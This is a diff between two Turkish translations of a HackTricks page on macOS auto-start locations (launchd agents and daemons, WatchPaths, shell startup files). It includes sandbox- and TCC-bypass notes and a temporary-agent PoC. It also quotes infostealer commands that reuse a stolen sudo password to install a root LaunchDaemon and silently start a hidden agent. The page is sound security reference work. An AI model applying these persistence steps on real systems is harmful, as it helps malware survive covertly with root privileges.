@@ -1,56 +1,56 @@
-# macOS Otomatik Başlatma
+# <span class="translation-source-anchor" id="macos-auto-start"></span>macOS Otomatik Başlatma
 
 {{#include ../banners/hacktricks-training.md}}
 
-Bu bölüm büyük ölçüde [**Beyond the good ol' LaunchAgents**](https://theevilbit.github.io/beyond/) blog serisine dayanır. Amacı, dosyaya yazmanın daha sonra kod yürütülmesine yol açabileceği konumları, yürütmeyi tetikleyen olayı ve gereken izinleri belirlemektir. Bir konumun mevcut olması, mekanizmanın etkin olduğunun kanıtı değildir. Aşağıda belirtilen yerel kontroller macOS 26.5.2'de (5 Ekim 2026) gerçekleştirildi; her macOS sürümündeki davranışı doğrulamaz.
+Bu bölüm büyük ölçüde [**Beyond the good ol' LaunchAgents**](https://theevilbit.github.io/beyond/) blog dizisinden yararlanılarak hazırlanmıştır. Amacı, dosya yazmanın daha sonra kod yürütülmesine yol açabileceği konumları, yürütmeyi tetikleyen olayı ve gereken izinleri belirlemektir. Bir konumun mevcut olması, mekanizmanın etkin olduğunun kanıtı değildir. Aşağıda belirtilen yerel kontroller macOS 26.5.2'de (5 Ekim 2026) gerçekleştirilmiştir; her macOS sürümündeki davranışı ortaya koymaz.
 
 > [!NOTE]
-> “Yazmayla tetiklenme” her zaman “yazdıktan hemen sonra çalışır” anlamına gelmez. Bazı konumlar yalnızca oturum açıldığında, belirli bir uygulama başlatıldığında veya kullanıcı bir eylem gerçekleştirdiğinde okunur. Önceden yapılandırılmış bir iş içindeki yazılabilir payload da yeni bir iş kaydetme izninden farklıdır. Bir tekniğe güvenmeden önce tek kullanımlık bir hesapta veya VM'de test edin.
+> “Yazmayla tetiklenme” her zaman “yazma işleminin hemen ardından çalışır” anlamına gelmez. Bazı konumlar yalnızca oturum açıldığında, belirli bir uygulama başlatıldığında veya kullanıcı bir işlem yaptığında okunur. Önceden yapılandırılmış bir işin içindeki yazılabilir bir yük de yeni bir iş kaydetme izninden farklıdır. Bir tekniğe güvenmeden önce geçici bir kullanıcı hesabında veya sanal makinede test edin.
 
-## Sandbox Bypass
+## <span class="translation-source-anchor" id="sandbox-bypass"></span>Sandbox Atlatma
 
 > [!TIP]
-> Burada **sandbox bypass** için kullanışlı başlangıç konumlarını bulabilirsiniz. Bu konumlar, **bir dosyaya yazarak** bir şey yürütmenize ve **beklemenize** olanak tanır; ardından çok **yaygın** bir **eylemin**, belirli bir **sürenin** veya root izni gerektirmeden genellikle sandbox içinden gerçekleştirebileceğiniz bir **eylemin** gerçekleşmesini beklersiniz.
+> Burada, bir şeyi yalnızca **bir dosyaya yazarak** ve çok **yaygın** bir **işlemi** **bekleyerek** yürütmenizi sağlayan **sandbox atlatma** için kullanışlı başlangıç noktalarını bulabilirsiniz, belirli bir **süre** boyunca bekleyerek ya da root izni gerektirmeden sandbox içinden genellikle gerçekleştirebileceğiniz bir **işlemle** .
 
 ### Launchd
 
-- Sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC Bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konumlar
+#### <span class="translation-source-anchor" id="locations"></span>Konumlar
 
 - **`/Library/LaunchAgents`**
-  - **Tetikleyici**: Kullanıcı oturumu açıldığında (veya açıkça kaydedildiğinde)
-  - Root gerekir
+  - **Tetikleyici**: Kullanıcı oturumu açma (veya açıkça kaydetme)
+  - Root izni gerekir
 - **`/Library/LaunchDaemons`**
-  - **Tetikleyici**: Sistem açılışında (veya açıkça kaydedildiğinde)
-  - Root gerekir
+  - **Tetikleyici**: Sistem açılışı (veya açıkça kaydetme)
+  - Root izni gerekir
 - **`/System/Library/LaunchAgents`**
-  - **Tetikleyici**: Kullanıcı oturumu açıldığında; Apple'ın korumalı sistem konumu
+  - **Tetikleyici**: Kullanıcı oturumu açma; korumalı Apple sistem konumu
 - **`/System/Library/LaunchDaemons`**
-  - **Tetikleyici**: Sistem açılışında; Apple'ın korumalı sistem konumu
+  - **Tetikleyici**: Sistem açılışı; korumalı Apple sistem konumu
 - **`~/Library/LaunchAgents`**
-  - **Tetikleyici**: Oturum yeniden açıldığında
+  - **Tetikleyici**: Oturumu yeniden açma
 
-`launchd` tarafından taranan bir `~/Library/LaunchDaemons` konumu yoktur. Kullanıcı başına işler `~/Library/LaunchAgents` içinde bulunur; sistem daemon dizini `/Library/LaunchDaemons` konumudur. [Apple'ın launchd başlangıç kılavuzu](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html), taranan konumları belgeler.
+`launchd` tarafından taranan bir `~/Library/LaunchDaemons` konumu yoktur. Kullanıcı başına işler `~/Library/LaunchAgents` altında bulunur; sistem daemon dizini ise `/Library/LaunchDaemons` konumudur. Taranan konumlar [Apple'ın launchd başlangıç kılavuzunda](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html) belgelenmiştir.
 
 > [!TIP]
-> İlginç bir bilgi: **`launchd`**, Mach-o `__Text.__config` bölümünde, launchd'nin başlatması gereken diğer bilinen servisleri içeren gömülü bir property list bulundurur. Ayrıca bu servisler, çalıştırılmaları ve başarıyla tamamlanmaları gerektiği anlamına gelen `RequireSuccess`, `RequireRun` ve `RebootOnSuccess` değerlerini içerebilir.
+> İlginç bir bilgi: **`launchd`** , Mach-O'nun `__Text.__config` bölümünde, launchd'nin başlatması gereken ve iyi bilinen başka hizmetleri içeren gömülü bir özellik listesine sahiptir. Ayrıca bu hizmetler, çalıştırılmaları ve başarıyla tamamlanmaları gerektiği anlamına gelen `RequireSuccess`, `RequireRun` ve `RebootOnSuccess` değerlerini içerebilir.
 >
-> Tabii ki, code signing nedeniyle değiştirilemez.
+> Elbette, kod imzalama nedeniyle değiştirilemez.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation"></span>Açıklama ve İstismar
 
-**`launchd`**, OX S kernel'in başlangıçta çalıştırdığı **ilk** **süreç**, kapanışta ise son tamamlanan süreçtir. Her zaman **PID 1** olmalıdır. Bu süreç, aşağıdaki konumlardaki **ASEP** **plist** dosyalarında belirtilen yapılandırmaları **okur ve yürütür**:
+**`launchd`** , OX S çekirdeğinin başlangıçta çalıştırdığı **ilk** **süreçtir** ve kapatma sırasında son tamamlanandır. Her zaman **PID 1** olmalıdır. Bu süreç, aşağıdaki konumlarda bulunan **ASEP** **plist** dosyalarında belirtilen yapılandırmaları **okur ve çalıştırır** :
 
-- `/Library/LaunchAgents`: Admin tarafından yüklenen kullanıcı başına agent'lar
-- `/Library/LaunchDaemons`: Admin tarafından yüklenen sistem genelindeki daemon'lar
-- `/System/Library/LaunchAgents`: Apple tarafından sağlanan kullanıcı başına agent'lar.
-- `/System/Library/LaunchDaemons`: Apple tarafından sağlanan sistem genelindeki daemon'lar.
+- `/Library/LaunchAgents`: Yönetici tarafından yüklenen, kullanıcı başına aracı işlemler
+- `/Library/LaunchDaemons`: Yönetici tarafından yüklenen, sistem genelindeki arka plan hizmetleri
+- `/System/Library/LaunchAgents`: Apple tarafından sağlanan, kullanıcı başına aracı işlemler.
+- `/System/Library/LaunchDaemons`: Apple tarafından sağlanan, sistem genelindeki arka plan hizmetleri.
 
-Kullanıcı oturum açtığında `launchd`, o kullanıcının `~/Library/LaunchAgents` konumundaki plist dosyalarını kullanıcının izinleriyle yükler. İşler kendi anahtarlarına göre başlatılır; bir plist dosyasının yüklenmesi, sürecin hemen yürütüleceği anlamına gelmez.
+Bir kullanıcı oturum açtığında `launchd`, o kullanıcının `~/Library/LaunchAgents` konumundaki plist dosyalarını o kullanıcının izinleriyle yükler. İşler, anahtarlarına göre başlatılır; bir plist dosyasının yüklenmiş olması, sürecin hemen çalıştırılacağı anlamına gelmez.
 
-**Agent'lar ve daemon'lar arasındaki temel fark, agent'ların kullanıcı oturum açtığında, daemon'ların ise sistem başlangıcında yüklenmesidir** (çünkü ssh gibi bazı servislerin, herhangi bir kullanıcı sisteme erişmeden önce çalıştırılması gerekir). Ayrıca agent'lar GUI kullanabilirken daemon'ların arka planda çalışması gerekir.
+**Aracı işlemlerle arka plan hizmetleri arasındaki temel fark, aracı işlemlerin kullanıcı oturum açtığında, arka plan hizmetlerinin ise sistem başlangıcında yüklenmesidir** (çünkü ssh gibi bazı hizmetlerin, herhangi bir kullanıcı sisteme erişmeden önce çalıştırılması gerekir). Aracı işlemler GUI kullanabilirken arka plan hizmetlerinin arka planda çalışması gerekir.
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -77,13 +77,13 @@ Kullanıcı oturum açtığında `launchd`, o kullanıcının `~/Library/LaunchA
 </plist>
 ```
 
-Her `ProgramArguments` öğesi ayrı bir argümandır; `launchd`, tek bir dizeyi shell komutu olarak ayrıştırmaz. Yukarıdaki düzeltilmiş örnek, yüklenmeden `plutil -lint /path/to/example.plist` komutuyla sözdizimi açısından denetlenebilir. `ProgramArguments`, `RunAtLoad` ve `KeepAlive` için yerel `man launchd.plist` girdisine bakın.
+Her `ProgramArguments` öğesi ayrı bir bağımsız değişkendir; `launchd`, tek bir dizeyi kabuk komutu olarak ayrıştırmaz. Yukarıdaki düzeltilmiş örneğin sözdizimi, yüklenmeden `plutil -lint /path/to/example.plist` kullanılarak denetlenebilir. `ProgramArguments`, `RunAtLoad` ve `KeepAlive` için yerel `man launchd.plist` sayfasına bakın.
 
-#### Mevcut işlerde dosya olayı tetikleyicileri
+#### <span class="translation-source-anchor" id="file-event-triggers-in-existing-jobs"></span>Mevcut işlerde dosya olayı tetikleyicileri
 
-**Önceden yüklenmiş** bir agent veya daemon, adlandırılmış bir yol değiştiğinde başlatılmak için `WatchPaths` kullanabilir. `QueueDirectories`, bir dizin boş değilken işi başlatır; `StartOnMount` ise bir birim bağlandığında başlatır. [Apple'ın launchd kılavuzunda](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html#//apple_ref/doc/uid/10000172i-CH2-SW9) `WatchPaths` ve `QueueDirectories` örnekleri bulunur. İzlenen dosyaya yazılması, **önceden yapılandırılmış işi** tetikler; yazma işlemini yapan kişi işin yürütülebilir dosyasını, betiğini veya işin yorumladığı verileri de denetleyebiliyorsa rastgele kod yürütme olanağı sağlar. Taranan veya kayıtlı bir konumun dışına yeni bir plist yazmak, tek başına onu yüklemez.
+**Zaten yüklenmiş** bir aracı işlem veya arka plan hizmeti, adlandırılmış bir yol değiştiğinde başlatılmak için `WatchPaths` kullanabilir. `QueueDirectories`, bir dizin boş değilken işi başlatır; `StartOnMount` ise bir birim bağlandığında başlatır. [Apple'ın launchd kılavuzunda](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html#//apple_ref/doc/uid/10000172i-CH2-SW9) `WatchPaths` ve `QueueDirectories` örnekleri bulunur. İzlenen bir dosyaya yazma işlemi, **önceden yapılandırılmış işi** tetikler; ancak bu, yalnızca yazan kişi işin yürütülebilir dosyasını, betiğini veya işin yorumladığı verileri de denetleyebiliyorsa keyfi kod yürütülmesini sağlar. Yeni bir plist dosyasını taranan veya kayıtlı bir konumun dışına yazmak, tek başına dosyanın yüklenmesini sağlamaz.
 
-Bu kendi kendini temizleyen PoC, benzersiz adlandırılmış **geçici bir kullanıcı agent'ı** kaydeder, yalnızca kendi izlenen dosyasını değiştirir ve agent'ı kaldırır. macOS 26.5.2 üzerinde oturum kapatma veya yeniden başlatma olmadan başarıyla çalıştırılmıştır:
+Bu kendi kendini temizleyen PoC, benzersiz bir adla **geçici bir kullanıcı aracısı** kaydeder, yalnızca kendi izlenen dosyasını değiştirir ve aracıyı kaldırır. macOS 26.5.2'de oturumu kapatmadan veya sistemi yeniden başlatmadan başarıyla çalıştırılmıştır:
 
 ```python
 import os, pathlib, plistlib, subprocess, tempfile, time, uuid
@@ -113,30 +113,30 @@ with tempfile.TemporaryDirectory(prefix="ht-watch-") as root:
         subprocess.run(["launchctl", "bootout", f"{target}/{label}"], check=True)
 ```
 
-Yerel çalıştırma `watch fired: True` yazdırdı ve `bootout` başarılı oldu. `launchctl bootstrap` burada yalnızca yalıtılmış PoC içinde kullanılır; zaten yüklenmiş bir job için **gerekli değildir**. Mevcut bir job'ı güvenli şekilde değerlendirmek için plist dosyasını ve çözümlenmiş `ProgramArguments` yolunu okuyun, ardından ilgili yürütülebilir dosyanın veya yorumlanan dosyanın değiştirmeden yazılabilir olup olmadığını kontrol edin.
+Yerel çalıştırma `watch fired: True` çıktısını verdi ve `bootout` başarıyla tamamlandı. Burada `launchctl bootstrap` yalnızca yalıtılmış PoC içinde kullanılıyor; zaten yüklenmiş bir iş için **gerekli** değil. Mevcut bir işi güvenli biçimde değerlendirmek için plist dosyasını ve çözümlenmiş `ProgramArguments` yolunu okuyun; ardından ilgili yürütülebilir dosyanın veya yorumlanan dosyanın, hiçbir değişiklik yapmadan yazılabilir olup olmadığını denetleyin.
 
-Bir **agent'ın kullanıcı oturum açmadan önce çalıştırılması gereken** durumlar vardır; bunlara **PreLoginAgents** denir. Örneğin, oturum açma sırasında yardımcı teknoloji sağlamak için kullanışlıdırlar. Bunlar `/Library/LaunchAgents` içinde de bulunabilir ([**burada**](https://github.com/HelmutJ/CocoaSampleCode/tree/master/PreLoginAgents) bir örnek görebilirsiniz).
+**Kullanıcı oturum açmadan önce çalıştırılması gereken aracı işlemler** de vardır; bunlara **PreLoginAgents** denir. Örneğin bu, oturum açma sırasında yardımcı teknolojilere erişim sağlamak için kullanışlıdır. Bunlar ayrıca `/Library/LaunchAgents` konumunda bulunabilir ([**burada**](https://github.com/HelmutJ/CocoaSampleCode/tree/master/PreLoginAgents) bir örneğe bakın).
 
 > [!TIP]
-> Yeni Daemons veya Agents yapılandırma dosyaları **bir sonraki yeniden başlatmadan sonra veya** `launchctl load <target.plist>` **kullanılarak yüklenecektir**. `.plist` uzantısı olmadan da `launchctl -F <file>` ile **yüklemek mümkündür** (ancak bu plist dosyaları yeniden başlatma sonrasında otomatik olarak yüklenmez).\
-> `launchctl unload <target.plist>` ile **yüklemeyi kaldırmak** da mümkündür (işaret ettiği işlem sonlandırılır),
+> Yeni Daemon veya Agent yapılandırma dosyaları **bir sonraki yeniden başlatmadan sonra veya** `launchctl load <target.plist>` kullanılarak **yüklenebilir; .plist dosyalarını bu uzantı olmadan yüklemek de mümkündür** `launchctl -F <file>` (ancak bu plist dosyaları yeniden başlatmanın ardından otomatik olarak yüklenmez).\
+> Ayrıca `launchctl unload <target.plist>` ile **yüklemeyi kaldırmak** mümkündür (işaret ettiği işlem sonlandırılır),
 >
-> Bir Agent'ın veya Daemon'ın **çalışmasını engelleyen** (ör. bir override gibi) **hiçbir şey olmadığından emin olmak için** şunu çalıştırın: `sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.smdb.plist`
+> Bir **Agent'ın** veya **Daemon'ın** **çalışıyor** **olmasını** **engelleyen** (bir geçersiz kılma gibi) hiçbir **şey** olmadığından **emin olmak** için şunu çalıştırın: `sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.smdb.plist`
 
-Mevcut kullanıcı tarafından yüklenen tüm agent ve daemon'ları listeleyin:
+Geçerli kullanıcı tarafından yüklenen tüm agent ve daemon'ları listeleyin:
 
 ```bash
 launchctl list
 ```
 
-#### Kötü amaçlı LaunchDaemon zinciri örneği (parolanın yeniden kullanılması)
+#### <span class="translation-source-anchor" id="example-malicious-launchdaemon-chain-password-reuse"></span>Kötü amaçlı bir LaunchDaemon zinciri örneği (parolanın yeniden kullanımı)
 
-Yakın zamanda görülen bir macOS infostealer, bir user agent ve root LaunchDaemon bırakmak için **ele geçirilmiş sudo parolasını** yeniden kullandı:<sup>[[1]](#references)</sup>
+Yakın zamanda görülen bir macOS bilgi hırsızı, bir kullanıcı agent'ı ve kök yetkili bir LaunchDaemon yerleştirmek için **ele geçirilmiş bir sudo parolasını** yeniden kullandı:<sup>[[1]](#references)</sup>
 
-- Agent döngüsünü `~/.agent` dosyasına yazın ve çalıştırılabilir hale getirin.
-- Bu agent’ı işaret eden bir plist’i `/tmp/starter` konumunda oluşturun.
+- Agent döngüsünü `~/.agent` konumuna yazın ve çalıştırılabilir hale getirin.
+- Bu agent'a işaret eden bir plist'i `/tmp/starter` konumunda oluşturun.
 - Çalınan parolayı `sudo -S` ile yeniden kullanarak dosyayı `/Library/LaunchDaemons/com.finder.helper.plist` konumuna kopyalayın, sahibini `root:wheel` olarak ayarlayın ve `launchctl load` ile yükleyin.
-- Çıktıyı ayırmak için agent’ı `nohup ~/.agent >/dev/null 2>&1 &` ile sessizce başlatın.
+- Çıktıyı ayırmak için `nohup ~/.agent >/dev/null 2>&1 &` aracılığıyla agent'ı sessizce başlatın.
 
 ```bash
 printf '%s\n' "$pw" | sudo -S cp /tmp/starter /Library/LaunchDaemons/com.finder.helper.plist
@@ -145,74 +145,74 @@ printf '%s\n' "$pw" | sudo -S launchctl load /Library/LaunchDaemons/com.finder.h
 nohup "$HOME/.agent" >/dev/null 2>&1 &
 ```
 > [!WARNING]
-> `/Library/LaunchDaemons` içine yerleştirilen bir daemon plist'i, kullanıcıya ait yapılmasıyla güvenli hâle gelmez. `launchd`, sistem görevleri için uygun sahiplik ve izinler gerektirir ve güvenli olmayan bir plist'i reddedebilir. Root'a ait bir daemon, yapılandırmasında başka bir hesap seçilmediği sürece normalde root olarak çalışır. Görevin `UserName` ve `GroupName` değerlerini, sahipliğini ve `launchctl` tanılamalarını kontrol edin; yalnızca plist sahibinin adına bakarak çalıştırma kimliğini çıkarsamayın.
+> `/Library/LaunchDaemons` konumuna yerleştirilen bir daemon plist'i, kullanıcı sahipliği verilerek güvenli hale gelmez. `launchd`, sistem işleri için uygun sahiplik ve izinler gerektirir ve güvenli olmayan bir plist'i reddedebilir. Kök kullanıcının sahibi olduğu bir daemon, yapılandırmasında başka bir hesap seçilmediği sürece normalde root olarak çalışır. İşin `UserName`, `GroupName`, sahiplik ve `launchctl` tanılamalarını kontrol edin; yalnızca plist sahibinin adına bakarak hangi kullanıcı kimliğiyle çalıştığını varsaymayın.
 
-#### launchd hakkında daha fazla bilgi
+#### <span class="translation-source-anchor" id="more-info-about-launchd"></span>launchd hakkında daha fazla bilgi
 
-**`launchd`**, **kernel** tarafından başlatılan **ilk** user mode sürecidir. Sürecin başarıyla başlaması gerekir ve **çıkamaz veya çökmemelidir**. Hatta bazı **sonlandırma sinyallerine** karşı **korunur**.
+**`launchd`** , çekirdekten başlatılan **ilk** kullanıcı modu işlemidir; **çekirdek**. İşlemin başlatılması **başarılı** olmalı ve işlem **sonlanmamalı veya çökmemelidir**. Hatta bazı **sonlandırma sinyallerine** karşı **korunur** .
 
-`launchd`'nin yapacağı ilk işlerden biri şu **daemon**'ların tümünü **başlatmaktır**:
+`launchd`'ın yapacağı ilk işlerden biri, aşağıdakiler gibi tüm **daemon'ları** **başlatmaktır** :
 
-- **Çalıştırılma zamanına göre çalışan timer daemon'ları**:
-  - `com.apple.atrun.plist`, macOS 26.5.2'de `StartInterval = 30` saniye ile `/usr/libexec/atrun`'ı çağırır; etkin durumu plist'in `Disabled` anahtarından farklı olabilir, çünkü launchd geçersiz kılmaları ayrı yerde tutar.
-  - `/usr/lib/cron/tabs` iş içerdiğinde `com.vix.cron.plist`, `/usr/sbin/cron`'u çağırır. `com.apple.systemstats.daily` farklı bir zamanlanmış servistir; cron daemon'ı değildir.
-- **Şunlar gibi network daemon'ları**:
-  - `org.cups.cups-lpd`: TCP'de (`SockType: stream`), `SockServiceName: printer` ile dinler
-    - SockServiceName bir port veya `/etc/services` içindeki bir servis olmalıdır
-  - `com.apple.xscertd.plist`: TCP'de 1640 portunu dinler
-- **Belirtilen bir yol değiştiğinde çalıştırılan path daemon'ları**:
-  - `com.apple.postfix.master`: `/etc/postfix/aliases` yolunu kontrol eder
-- **IOKit notification daemon'ları**:
+- Çalıştırılma zamanına göre ayarlanan **zamanlayıcı daemon'ları** :
+  - `com.apple.atrun.plist`, macOS 26.5.2'de `StartInterval = 30` saniye ayarıyla `/usr/libexec/atrun`'ı çağırır; launchd geçersiz kılmaları ayrı tuttuğundan, hizmetin etkin durumu plist'teki `Disabled` anahtarından farklı olabilir.
+  - `com.vix.cron.plist`, `/usr/lib/cron/tabs` iş içerdiğinde `/usr/sbin/cron`'u çağırır. `com.apple.systemstats.daily`, cron daemon'ı değil, farklı bir zamanlanmış hizmettir.
+- **Ağ arka plan süreçleri** gibi:
+  - `org.cups.cups-lpd`: TCP'yi dinler (`SockType: stream`); `SockServiceName: printer`
+    - SockServiceName, bir bağlantı noktası veya `/etc/services` içindeki bir hizmet olmalıdır.
+  - `com.apple.xscertd.plist`: 1640 numaralı TCP bağlantı noktasını dinler.
+- Belirtilen bir yol değiştiğinde çalıştırılan **yol arka plan süreçleri** :
+  - `com.apple.postfix.master`: `/etc/postfix/aliases` yolunu denetler.
+- **IOKit bildirim arka plan süreçleri**:
   - `com.apple.xartstorageremoted`: `"com.apple.iokit.matching" => { "com.apple.device-attach" => { "IOMatchLaunchStream" => 1 ...`
-- **Mach port:**
-  - `com.apple.xscertd-helper.plist`: `MachServices` girdisinde `com.apple.xscertd.helper` adını belirtir
-- **UserEventAgent:**
-  - Bu, önceki örnekten farklıdır. Belirli olaylara yanıt olarak launchd'nin uygulamaları başlatmasını sağlar. Ancak bu durumda kullanılan ana binary `launchd` değil, `/usr/libexec/UserEventAgent`'tır. Eklentileri, SIP tarafından kısıtlanan `/System/Library/UserEventPlugins/` klasöründen yükler. Her eklenti başlatıcısını `XPCEventModuleInitializer` anahtarında veya eski eklentilerde `Info.plist` dosyasının `CFPluginFactories` sözlüğündeki `FB86416D-6164-2070-726F-70735C216EC0` anahtarı altında belirtir.
+- **Mach bağlantı noktası:**
+  - `com.apple.xscertd-helper.plist`: `MachServices` girdisinde `com.apple.xscertd.helper` adını belirtir.
+- **Kullanıcı Olayı Aracısı:**
+  - Bu, öncekinden farklıdır. Belirli bir olaya yanıt olarak launchd'nin uygulamaları başlatmasını sağlar. Ancak bu durumda ilgili ana ikili dosya `launchd` değil, `/usr/libexec/UserEventAgent`'tir. Eklentileri SIP tarafından kısıtlanan /System/Library/UserEventPlugins/ klasöründen yükler; burada her eklenti başlatıcısını `XPCEventModuleInitializer` anahtarında belirtir veya eski eklentilerde, `Info.plist` dosyasındaki `FB86416D-6164-2070-726F-70735C216EC0` anahtarının altındaki `CFPluginFactories` sözlüğünde belirtir.
 
-### shell başlangıç dosyaları
+### <span class="translation-source-anchor" id="shell-startup-files"></span>kabuk başlangıç dosyaları
 
-Yazı: [https://theevilbit.github.io/beyond/beyond_0001/](https://theevilbit.github.io/beyond/beyond_0001/)<sup>[[2]](#references)</sup>\
-Yazı (xterm): [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
+Açıklama: [https://theevilbit.github.io/beyond/beyond_0001/](https://theevilbit.github.io/beyond/beyond_0001/)<sup>[[2]](#references)</sup>\
+Açıklama (xterm): [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
 
-- Sandbox'ı atlatmak için yararlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak bu dosyaları yükleyen bir shell çalıştıran TCC bypass'a sahip bir uygulama bulmanız gerekir
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC'yi aşma: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak bu dosyaları yükleyen bir kabuğu çalıştıran TCC atlatma yöntemine sahip bir uygulama bulmanız gerekir.
 
-#### Konumlar
+#### <span class="translation-source-anchor" id="locations-1"></span>Konumlar
 
 - **`~/.zshenv`** (veya daha yeni derlenmiş **`~/.zshenv.zwc`**)
-  - **Tetikleyici**: Etkileşimsiz `zsh -c` dahil, sıradan her zsh çağrısı; `zsh -f` kullanıcı başlangıç dosyalarını atlar.
+  - **Tetikleyici**: Etkileşimsiz bir `zsh -c` çağrısı da dâhil olmak üzere, sıradan herhangi bir zsh çağrısı; `zsh -f` kullanıcı başlangıç dosyalarını atlar.
 - **`~/.zshrc`**
   - **Tetikleyici**: Etkileşimli zsh başlatılır.
 - **`~/.zprofile`, `~/.zlogin`**
-  - **Tetikleyici**: Login zsh başlatılır; bu dosyalar sırasıyla `.zshrc` öncesinde ve sonrasında okunur.
+  - **Tetikleyici**: Giriş zsh'i başlatılır; bunlar sırasıyla `.zshrc`'den önce ve sonra okunur.
 - **`/etc/zshenv`, `/etc/zprofile`, `/etc/zshrc`, `/etc/zlogin`**
-  - **Tetikleyici**: zsh ile bir terminal açılır
-  - Root gerekir
+  - **Tetikleyici**: zsh ile bir terminal açın
+  - Root yetkisi gerekir
 - **`~/.zlogout`**
-  - **Tetikleyici**: Login zsh normal şekilde çıkar; her terminal veya shell çıkışında değil.
+  - **Tetikleyici**: Giriş zsh'i normal biçimde sonlanır; her terminal veya kabuk kapanışında değil.
 - **`/etc/zlogout`**
-  - **Tetikleyici**: zsh ile bir terminalden çıkılır
-  - Root gerekir
-- **`man zsh`** içinde potansiyel olarak daha fazlası
+  - **Tetikleyici**: zsh ile bir terminalden çıkın
+  - Root yetkisi gerekir
+- Daha fazlası şurada olabilir: **`man zsh`**
 - **`~/.bashrc`**
-  - **Tetikleyici**: Etkileşimli **login olmayan** Bash başlatılır. Etkileşimli login Bash bu dosyayı yalnızca bir login dosyası açıkça kaynak olarak eklerse okur.
+  - **Tetikleyici**: Etkileşimli **giriş yapmayan** Bash'i başlatın. Etkileşimli bir giriş Bash'i bu dosyayı yalnızca bir giriş dosyası açıkça kaynak olarak alırsa okur.
 - **`~/.bash_profile`, `~/.bash_login`, `~/.profile`**
-  - **Tetikleyici**: Login Bash başlatılır; bu sıradaki okunabilir ilk dosya çalıştırılır. Önceki dosyalardan biri varsa `~/.profile` atlanır.
+  - **Tetikleyici**: Giriş Bash'ini başlatın; bu sıradaki ilk okunabilir dosya çalıştırılır. Önceki dosyalardan biri varsa `~/.profile` atlanır.
 - **`/etc/profile`**
-  - **Tetikleyici**: Login Bash başlatılır; bu dosyayı değiştirmek için root gerekir.
+  - **Tetikleyici**: Giriş Bash'ini başlatın; bunu değiştirmek için root yetkisi gerekir.
 - **`~/.tcshrc`** veya bu yoksa **`~/.cshrc`**
-  - **Tetikleyici**: Bu Mac'te etkileşimsiz `tcsh -c` dahil, `tcsh` başlatılır. Kullanıcının gerçekten `tcsh` çağırması gerekir; macOS'un varsayılan shell'i değildir.
+  - **Tetikleyici**: Bu Mac'te etkileşimsiz `tcsh -c` dahil, `tcsh`'i başlatın. Kullanıcı gerçekten `tcsh`'i çalıştırmalıdır; macOS'un varsayılan kabuğu değildir.
 - **`~/.login`**
-  - **Tetikleyici**: Login `tcsh`, rc dosyasından sonra başlatılır.
+  - **Tetikleyici**: rc dosyasından sonra bir giriş `tcsh`'i başlatın.
 - `~/.xinitrc`, `~/.xserverrc`, `/opt/X11/etc/X11/xinit/xinitrc.d/`
-  - **Tetikleyici**: xterm ile tetiklenmesi beklenir, ancak **kurulu değildir** ve kurulduktan sonra bile şu hata oluşur: xterm: `DISPLAY is not set`<sup>[[3]](#references)</sup>
+  - **Tetikleyici**: xterm ile tetiklenmesi bekleniyor, ancak **yüklü değil** ; yüklendikten sonra bile şu hata veriliyor: xterm: `DISPLAY is not set`<sup>[[3]](#references)</sup>
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-1"></span>Açıklama ve İstismar
 
-`zsh` veya `bash` gibi bir shell ortamı başlatılırken **belirli başlangıç dosyaları çalıştırılır**. macOS şu anda varsayılan shell olarak `/bin/zsh` kullanır. Terminal veya SSH'nin login ya da etkileşimli shell başlatması kendi yapılandırmalarına bağlıdır; yukarıdaki her dosyanın her oturumda çalıştığını varsaymayın. macOS'ta `bash` ve `sh` de bulunur, ancak kullanılmaları için açıkça çağrılmaları gerekir.<sup>[[2]](#references)</sup> [zsh başlangıç dosyası başvurusu](https://zsh.sourceforge.io/Doc/Release/Files.html), dosyaların okunma sırasını, `ZDOTDIR` geçersiz kılmasını ve `.zwc` kuralını belirtir.
+`zsh` veya `bash` gibi bir kabuk ortamı başlatılırken **bazı başlangıç dosyaları çalıştırılır**. macOS şu anda varsayılan kabuk olarak `/bin/zsh`'i kullanıyor. Terminal'in veya SSH'nin bir giriş ya da etkileşimli kabuk başlatması kendi yapılandırmasına bağlıdır; yukarıdaki dosyaların her oturumda çalıştığını varsaymayın. macOS'ta `bash` ve `sh` de bulunur, ancak kullanılmaları için açıkça çağrılmaları gerekir.<sup>[[2]](#references)</sup> [zsh başlangıç dosyası başvurusu](https://zsh.sourceforge.io/Doc/Release/Files.html) sıralamayı, `ZDOTDIR` geçersiz kılmasını ve `.zwc` kuralını belirtir.
 
-macOS 26.5.2'de, geçici bir `ZDOTDIR` kullanılarak aşağıdaki salt okunur deney yapıldı. Gerçek bir shell başlangıç dosyası değiştirilmeden hangi kullanıcı dosyalarının okunduğunu gösterir:
+Aşağıdaki salt okunur deneyde macOS 26.5.2 üzerinde geçici bir `ZDOTDIR` kullanıldı. Hangi kullanıcı dosyalarının okunduğunu gösterir; gerçek bir kabuk başlangıç dosyası değiştirilmedi:
 
 ```bash
 lab=$(mktemp -d)
@@ -227,34 +227,34 @@ done
 rm -r "$lab"
 ```
 
